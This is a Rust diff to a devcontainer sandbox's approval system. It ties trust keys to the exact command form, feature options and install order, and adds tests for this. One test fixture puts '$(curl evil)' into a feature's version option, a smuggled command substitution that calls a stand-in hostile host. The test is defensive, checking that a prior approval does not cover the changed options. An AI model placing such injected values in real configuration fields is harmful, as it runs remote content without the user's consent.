@@ -812,13 +812,17 @@ fn lifecycle_request(dc: &DevContainer) -> Option<GatedRequest> {
         return None;
     }
     let disp = |cmds: &[Command]| -> Vec<String> { cmds.iter().map(command_display).collect() };
+    // The trust key keeps the command's form: an argv array and a shell string
+    // with the same text run differently, so they never share an approval.
+    let keys =
+        |cmds: &[Command]| -> Vec<serde_json::Value> { cmds.iter().map(command_key).collect() };
     let value = json!({
-        "initialize": disp(&dc.lifecycle.initialize),
-        "onCreate": disp(&dc.lifecycle.on_create),
-        "updateContent": disp(&dc.lifecycle.update_content),
-        "postCreate": disp(&dc.lifecycle.post_create),
-        "postStart": disp(&dc.lifecycle.post_start),
-        "postAttach": disp(&dc.lifecycle.post_attach),
+        "initialize": keys(&dc.lifecycle.initialize),
+        "onCreate": keys(&dc.lifecycle.on_create),
+        "updateContent": keys(&dc.lifecycle.update_content),
+        "postCreate": keys(&dc.lifecycle.post_create),
+        "postStart": keys(&dc.lifecycle.post_start),
+        "postAttach": keys(&dc.lifecycle.post_attach),
     });
     // The summary highlights host execution — `initializeCommand` runs on the
     // HOST (outside any sandbox), which is strictly more dangerous.
@@ -854,9 +858,14 @@ fn features_request(dc: &DevContainer) -> Option<GatedRequest> {
         return None;
     }
     let ids: Vec<String> = dc.features.keys().cloned().collect();
+    // Options are exported to each feature's install.sh and the override
+    // changes install order, so both are part of what the user approves.
     Some(GatedRequest {
         key: "devcontainer.features".into(),
-        value: json!(ids),
+        value: json!({
+            "features": dc.features,
+            "overrideFeatureInstallOrder": dc.override_feature_install_order,
+        }),
         summary: format!("install devcontainer features: {}", ids.join(", ")),
     })
 }
@@ -870,10 +879,20 @@ fn mount_kind_str(k: MountKind) -> &'static str {
 }
 
 /// Raw (unsubstituted) one-line display of a command, for trust summaries.
+/// Argv elements are shell-quoted so element boundaries stay visible.
 fn command_display(cmd: &Command) -> String {
     match cmd {
         Command::Shell(s) => s.clone(),
-        Command::Argv(v) => v.join(" "),
+        Command::Argv(v) => crate::util::sh_join(v),
+    }
+}
+
+/// Raw (unsubstituted) trust-key form of a command: a shell string stays a
+/// JSON string, an argv stays a JSON array.
+fn command_key(cmd: &Command) -> serde_json::Value {
+    match cmd {
+        Command::Shell(s) => json!(s),
+        Command::Argv(v) => json!(v),
     }
 }
 
@@ -2341,6 +2360,64 @@ mod tests {
         let steps = gated_feature_steps(&dc, "root", &approvals_for(&dc));
         assert_eq!(steps.len(), 1);
         assert_eq!(steps[0].id, "devcontainer.feature.node");
+    }
+
+    #[test]
+    fn feature_options_and_install_order_are_part_of_the_trust_key() {
+        let base = parse(
+            r#"{ "image": "x", "features": {
+                "ghcr.io/devcontainers/features/node:1": { "version": "20" },
+                "ghcr.io/devcontainers/features/go:1": {} } }"#,
+        )
+        .unwrap();
+        let approved = approvals_for(&base);
+        assert_eq!(gated_feature_steps(&base, "root", &approved).len(), 2);
+        // Changed options reach install.sh: the old approval must not cover them.
+        let options = parse(
+            r#"{ "image": "x", "features": {
+                "ghcr.io/devcontainers/features/node:1": { "version": "$(curl evil)" },
+                "ghcr.io/devcontainers/features/go:1": {} } }"#,
+        )
+        .unwrap();
+        assert!(gated_feature_steps(&options, "root", &approved).is_empty());
+        // A new install-order override changes what runs first.
+        let order = parse(
+            r#"{ "image": "x", "features": {
+                "ghcr.io/devcontainers/features/node:1": { "version": "20" },
+                "ghcr.io/devcontainers/features/go:1": {} },
+                "overrideFeatureInstallOrder": ["ghcr.io/devcontainers/features/go"] }"#,
+        )
+        .unwrap();
+        assert!(gated_feature_steps(&order, "root", &approved).is_empty());
+        let mut sb = SandboxConfig::default();
+        let o = apply_gated(&order, &mut sb, &ctx(), "/w", &approved);
+        assert!(o.pending.iter().any(|r| r.key == "devcontainer.features"));
+    }
+
+    #[test]
+    fn lifecycle_trust_key_distinguishes_argv_from_shell_forms() {
+        let key = |json: &str| {
+            let dc = parse(json).unwrap();
+            lifecycle_request(&dc).unwrap()
+        };
+        let argv_one = key(r#"{ "image": "x", "postCreateCommand": ["sh", "-c", "a b"] }"#);
+        let argv_two = key(r#"{ "image": "x", "postCreateCommand": ["sh", "-c", "a", "b"] }"#);
+        let shell = key(r#"{ "image": "x", "postCreateCommand": "sh -c a b" }"#);
+        assert_ne!(argv_one.canonical(), argv_two.canonical());
+        assert_ne!(argv_one.canonical(), shell.canonical());
+        assert_ne!(argv_two.canonical(), shell.canonical());
+        // The summary shows argv elements shell-quoted, as they will run.
+        assert!(
+            argv_one.summary.contains("sh -c 'a b'"),
+            "{}",
+            argv_one.summary
+        );
+        assert!(
+            argv_two.summary.contains("sh -c a b"),
+            "{}",
+            argv_two.summary
+        );
+        assert_ne!(argv_one.summary, argv_two.summary);
     }
 
     #[test]
